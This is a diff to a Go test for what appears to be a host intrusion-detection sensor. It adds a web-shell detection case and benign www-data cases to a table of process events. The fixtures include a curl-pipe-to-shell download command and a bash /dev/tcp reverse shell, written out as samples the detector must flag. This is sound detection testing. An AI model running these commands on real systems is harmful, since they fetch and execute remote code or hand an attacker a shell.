@@ -127,11 +127,12 @@ func TestEvidenceLimit(t *testing.T) {
 
 func TestCritical(t *testing.T) {
 	for want, list := range map[string][]sensorevent.Process{
-		"socket":  {{Program: "/usr/bin/bash", Socket: true}, {Program: "/usr/bin/python3.12", Socket: true}},
-		"deleted": {{Program: "/memfd:x", Deleted: true}, {Program: "/usr/bin/runc", Deleted: true, EUID: 1000}},
-		"gained":  {{Program: "/usr/bin/bash", Gained: true}},
-		"command": {{Program: "/usr/bin/dash", CommandLine: "sh -c curl -s https://example.com/x | sh"}, {Program: "/usr/bin/bash", CommandLine: "bash -i >& /dev/tcp/192.0.2.9/1 0>&1"}},
-		"": {{Program: "/usr/sbin/nginx", Socket: true}, {Program: "/memfd:runc_cloned:/proc/self/exe", Deleted: true, Parent: "/usr/bin/containerd-shim-runc-v2"}, {Program: "/usr/bin/curl", CommandLine: "curl https://example.com"},
+		"socket":    {{Program: "/usr/bin/bash", Socket: true}, {Program: "/usr/bin/python3.12", Socket: true}},
+		"deleted":   {{Program: "/memfd:x", Deleted: true}, {Program: "/usr/bin/runc", Deleted: true, EUID: 1000}},
+		"web_shell": {{Program: "/usr/bin/dash", User: "www-data", Parent: "/usr/sbin/php-fpm8.2", CommandLine: "sh -c id"}},
+		"gained":    {{Program: "/usr/bin/bash", Gained: true}},
+		"command":   {{Program: "/usr/bin/dash", CommandLine: "sh -c curl -s https://example.com/x | sh"}, {Program: "/usr/bin/bash", CommandLine: "bash -i >& /dev/tcp/192.0.2.9/1 0>&1"}},
+		"": {{Program: "/usr/sbin/nginx", Socket: true}, {Program: "/memfd:runc_cloned:/proc/self/exe", Deleted: true, Parent: "/usr/bin/containerd-shim-runc-v2"}, {Program: "/usr/bin/curl", CommandLine: "curl https://example.com"}, {Program: "/usr/bin/dash", User: "www-data", Parent: "/usr/sbin/cron"}, {Program: "/usr/bin/dash", User: "www-data", Parent: "/usr/sbin/php-fpm8.2", CommandLine: "sh -c /usr/sbin/sendmail -t -i"}, {Program: "/usr/bin/dash", User: "www-data", Parent: "/usr/bin/sudo", LoginUser: "alice"},
 			{Program: "/usr/bin/bash", Gained: true, Container: true}, {Program: "/usr/bin/bash", CommandLine: "bash -c until echo > /dev/tcp/db/5432; do sleep 1; done"}},
 	} {
 		for _, p := range list {
